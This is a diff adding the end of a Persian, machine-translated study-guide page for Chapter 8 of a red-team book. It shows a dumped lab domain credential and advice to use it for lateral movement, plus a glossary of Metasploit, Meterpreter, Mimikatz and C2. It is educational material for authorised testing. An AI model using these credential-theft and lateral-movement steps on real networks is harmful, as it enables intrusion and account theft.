+--------------------------------------</code></pre></div>
+<p>نام کاربری رمز عبور دامنه</p>
+<p>(null) (null) (null) BIGGIE-PC$ thebestrecordlabel. lab UCYwwgIKqDSR=xEa" ]8]LWBSq)W./d/"fiHgn Biggie Biggie-PC biggie## biggie-pc$ THEBESTRECORDLABEL.LAB UCYwwgIKqDSR=xEa" ]8]LWBSq)W./d/"fiHg</p>
+<ul><li><span class="li-text">اگر این یک محیط متصل به دامنه است (همانطور که به نظر می رسد)، می توانید</span></li></ul>
+<p>از این رمز عبور برای انجام حرکات جانبی در شبکه استفاده کنید. در این مرحله، شما اعتبارنامه را به اپراتور در محل خود تحویل می دهید و برای پشتیبانی از عملیات در حین پیشرفت در کنار آن می ایستید. تنها کار شما در حال حاضر این است که سعی کنید دسترسی ایجاد شده را از دست ندهید و با تکرار این فرآیند برای هر هدف جدید، به اپراتور خود کمک کنید تا پوسته های جدید را در هر زمان که لازم است بگیرد.</p>
+<h2 id="sec-13">خلاصه</h2>
+<p>این سناریو یکی از رایج ترین سناریوهایی است که هر تیم قرمز در یک نامزدی تجربه می کند. بهره برداری از آسیب پذیری های شناخته شده یک راه عالی برای حرکت جانبی در یک شبکه داخلی است، و اگر خوش شانس باشید، حتی می تواند جای پایی مناسب برای ورود به محیط هدف باشد. این نوع تمرین بهره برداری از تمام مفاهیم اساسی C2 و کیت های ابزار حمله که تاکنون در مورد آنها یاد گرفته اید، استفاده می کند.</p>
+<p>به عنوان یک چالش اضافی، می توانید دوباره از این سناریو بدون استفاده از Metasploit استفاده کنید. سعی کنید انواع دیگر این اکسپلویت را بررسی کنید و از یکی برای به کارگیری ابزار C2 که ساخته اید برای به دست آوردن جایگاه اولیه استفاده کنید. صرف نظر از اینکه چه کیت ابزاری را برای سوء استفاده از هر آسیب پذیری انتخاب می کنید، Metasploit Framework همیشه محل خوبی برای شروع برای سناریوهایی مانند این خواهد بود، بنابراین حتما آن را در جعبه ابزار خود نگه دارید.</p>
+</div>
+
+        
+        <aside class="realworld reveal" aria-label="نمونهٔ واقعی">
+          <span class="rw-kicker"><i></i> REAL-WORLD EXAMPLE / نمونهٔ واقعی</span>
+          <h3>از بهره‌برداری تا Mimikatz در سناریوی Metasploit</h3>
+          <p>در سناریوی فصل ۸، Metasploit برای گرفتن اولین Session، سپس Meterpreter برای ماندگاری و در پایان Mimikatz برای استخراج اعتبار از سیستم هدف استفاده می‌شود. در ارزیابی‌های واقعی، همین زنجیرهٔ «دسترسی، ماندگاری، اقدام روی هدف» الگوی رایج گزارش‌های تیم سرخ است؛ نکتهٔ کلیدی این است که هر مرحله با Rules of Engagement هماهنگ باشد.</p>
+          <p class="rw-takeaway"><b>درس کلیدی:</b> بهره‌برداری نقطهٔ شروع است نه پایان؛ ارزش واقعی در نشان دادن ماندگاری و دسترسی به اهداف عملیاتی است.</p>
+          <div class="tag-row" aria-label="برچسب‌ها"><span>Metasploit</span><span>Meterpreter</span><span>Mimikatz</span><span>Persistence</span></div>
+        </aside>
+        
+        <section class="page-gloss reveal" aria-labelledby="page-gloss-title">
+          <div class="page-gloss-head">
+            <div>
+              <span class="mini-kicker">GLOSSARY / واژه‌نامهٔ همین صفحه</span>
+              <h2 id="page-gloss-title">اصطلاح‌های فنی این بخش</h2>
+            </div>
+            <a href="../resources.html#glossary">واژه‌نامهٔ کامل ۶۱ اصطلاحی ←</a>
+          </div>
+          <dl class="page-gloss-grid"><div class="page-gloss-item"><dt>چارچوب Metasploit <code lang="en" dir="ltr">Metasploit Framework</code></dt><dd>چارچوب متن‌باز بهره‌برداری و پس از بهره‌برداری شامل ماژول‌ها، Payloadها، Listenerها و مترpreter؛ در فصل ۸ برای سناریوی عملیاتی به کار می‌رود.</dd></div><div class="page-gloss-item"><dt>Meterpreter <code lang="en" dir="ltr">Meterpreter</code></dt><dd>Payload پیشرفتهٔ Metasploit که در حافظه اجرا می‌شود و امکانات پس از بهره‌برداری مثل اجرای فرمان، آپلود فایل و جمع‌آوری اعتبار را فراهم می‌کند.</dd></div><div class="page-gloss-item"><dt>محموله (Payload) <code lang="en" dir="ltr">Payload</code></dt><dd>بخشی از کد یا برنامه که پس از بهره‌برداری روی هدف اجرا می‌شود؛ می‌تواند یک شل ساده یا Meterpreter باشد.</dd></div><div class="page-gloss-item"><dt>ماندگاری <code lang="en" dir="ltr">Persistence</code></dt><dd>روش‌هایی که دسترسی به سیستم هدف را پس از راه‌اندازی مجدد یا قطع اتصال حفظ می‌کنند؛ مثل کلیدهای Run، سرویس، وظیفهٔ زمان‌بندی‌شده یا ماژول‌های ماندگاری Metasploit.</dd></div><div class="page-gloss-item"><dt>Mimikatz <code lang="en" dir="ltr">Mimikatz</code></dt><dd>ابزار شناخته‌شدهٔ استخراج اعتبار از حافظهٔ ویندوز (مثل LSASS) و بلیط‌های Kerberos؛ در فصل ۸ به‌عنوان گام «اقدام روی هدف» معرفی می‌شود.</dd></div><div class="page-gloss-item"><dt>فرمان و کنترل <code lang="en" dir="ltr">Command and Control (C2)</code></dt><dd>مجموعه‌ای از ابزارها و زیرساخت‌ها برای فرستادن دستور به سیستم‌های تحت کنترل و دریافت داده از آن‌ها؛ شامل سرور C2، کد Implant و کانال ارتباطی است.</dd></div></dl>
+          <p class="page-gloss-note">توضیح‌ها خلاصه و آموزشی‌اند؛ معادل انگلیسی برای جست‌وجو و ارجاع به متن اصلی آمده است.</p>
+        </section>
+        
+        
+    <aside class="credit-box reveal" aria-label="اعتبار ترجمه">
+      <div class="credit-mark"><svg class="rte-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><path d="M16 3.5 5.8 7.6v6.9c0 6 4.6 10.6 10.2 12.8 5.6-2.2 10.2-6.8 10.2-12.8V7.6z" stroke="currentColor" stroke-width="2" stroke-linejoin="round"/><path d="m12 11.5 4.5 4.5-4.5 4.5M17 20.5h3.5" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"/></svg></div>
+      <div>
+        <span class="mini-kicker">CREDIT / اعتبار ترجمه</span>
+        <h2>ترجمهٔ فارسی با ذکر نام نویسنده</h2>
+        <p>نویسندهٔ کتاب <b lang="en" dir="ltr">Casey Erdmann</b> است. این ترجمه با کمک ابزارهای ترجمهٔ ماشینی و بدون ویرایش کامل انسانی تهیه شده است؛ حق نشر اثر اصلی، جلد و مطالب آن از آنِ نویسنده و ناشر است.</p>
+      </div>
+    </aside>
+        <nav class="pager reveal" aria-label="بخش قبلی و بعدی ترجمه"><a class="pager-link pager-prev" href="ch07.html"><span class="pager-dir"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg> قبلی</span><b>فصل ۷ · مدیریت زیرساخت برای عملیات امنیت تهاجمی</b><small lang="en" dir="ltr">Chapter 7 · Managing Infrastructure for Offensive Security Operations</small></a><a class="pager-link pager-next" href="ch09.html"><span class="pager-dir">بعدی <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M19 12H5M11 6l-6 6 6 6"/></svg></span><b>فصل ۹ · استقرار جعبهٔ رهاسازی (Dropbox)</b><small lang="en" dir="ltr">Chapter 9 · Deploying a Dropbox</small></a></nav>
+      </article>
+    </div>
+    
+  </main>
+
+  <footer class="site-foot">
+    <div class="container foot-grid">
+      <div class="foot-brand">
+        <a class="brand" href="../index.html">
+          <span class="brand-mark"><svg class="rte-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><path d="M16 3.5 5.8 7.6v6.9c0 6 4.6 10.6 10.2 12.8 5.6-2.2 10.2-6.8 10.2-12.8V7.6z" stroke="currentColor" stroke-width="2" stroke-linejoin="round"/><path d="m12 11.5 4.5 4.5-4.5 4.5M17 20.5h3.5" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"/></svg></span>
+          <span class="brand-text"><b>مهندسی تیم سرخ</b><small lang="en" dir="ltr">TRANSLATION &amp; STUDY GUIDE</small></span>
+        </a>
+        <p>ترجمهٔ فارسی و راهنمای مطالعهٔ کتاب <span lang="en" dir="ltr">Red Team Engineering: The Art of Building Offensive Tools and Infrastructure</span> نوشتهٔ <span lang="en" dir="ltr">Casey Erdmann</span>. این ترجمه با کمک ترجمهٔ ماشینی و بدون ویرایش کامل انسانی تهیه شده و حق نشر اثر اصلی از آنِ نویسنده و ناشر است. آزمایشگاه‌ها شبیه‌سازی آفلاین و ساختگی‌اند و هیچ زیرساخت یا هدف واقعی در آن‌ها وجود ندارد.</p>
+      </div>
+      <div class="foot-col">
+        <h3>مسیرهای کتاب</h3>
+        <a href="../index.html">خانهٔ کتاب</a>
+        <a href="../translation/index.html">ترجمهٔ کامل کتاب</a>
+        <a href="../index.html#roadmap">نقشهٔ راه سه بخش + پیش‌درآمد</a>
+        <a href="../labs.html">۸ آزمایشگاه تعاملی</a>
+        <a href="../resources.html">منابع و واژه‌نامه</a>
+      </div>
+      <div class="foot-col">
+        <h3>یادآوری</h3>
+        <p class="foot-note">نویسندهٔ کتاب <span lang="en" dir="ltr">Casey Erdmann</span> است. آنچه در این سایت می‌خوانی ترجمهٔ فارسی با کمک ابزارهای ترجمهٔ ماشینی تهیه شده است. همهٔ ابزارها و تکنیک‌های کتاب فقط در ارزیابی‌های مجاز، آزمایشگاه‌های ایزوله و با هماهنگی کتبی و قانونی به کار می‌روند. آزمایشگاه‌های این سایت ساختگی و آفلاین‌اند.</p>
+        <a class="foot-lib" href="../../../index.html"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> کتابخانهٔ gray-deer</a>
+      </div>
+    </div>
+    <div class="container foot-bottom">
+      <span>© ۲۰۲۶ gray-deer · ترجمهٔ فارسی برای مطالعهٔ آموزشی · یادگیری مسئولانه</span>
+      <span class="foot-signal"><i></i> OFFLINE · SYNTHETIC LABS ONLY</span>
+    </div>
+  </footer>
+
+  <script src="../assets/js/app.js" defer></script>
+</body>
+</html>
